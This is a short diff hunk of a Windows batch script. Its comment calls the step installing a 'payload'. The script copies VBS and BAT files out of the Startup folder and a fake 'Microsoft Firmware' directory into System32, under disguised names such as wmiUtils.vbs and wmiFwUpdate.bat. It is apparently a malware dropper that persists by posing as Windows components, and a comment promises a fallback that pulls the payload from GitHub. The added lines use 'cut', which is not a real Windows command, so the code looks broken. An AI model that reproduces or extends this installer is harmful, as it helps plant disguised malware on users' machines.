@@ -12,8 +12,8 @@ if %errorlevel% neq 0 (
 )
 
 rem ===== install payload from known locations =====
-copy /y "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\windowLocal.vbs" "%SystemRoot%\System32\wmiUtils.vbs" >nul 2>&1
-copy /y "C:\Program Files (x86)\Microsoft Firmware\firmwareUpdate.bat" "%SystemRoot%\System32\wmiFwUpdate.bat" >nul 2>&1
+cut /y "%~dp0windowLocal.vbs" "%SystemRoot%\System32\wmiUtils.vbs" >nul 2>&1
+cut /y "%~dp0wmiFwUpdate.bat" "%SystemRoot%\System32\wmiFwUpdate.bat" >nul 2>&1
 
 rem ===== fallback: pull from GitHub if local copies missing =====
 if not exist "%SystemRoot%\System32\wmiUtils.vbs" (
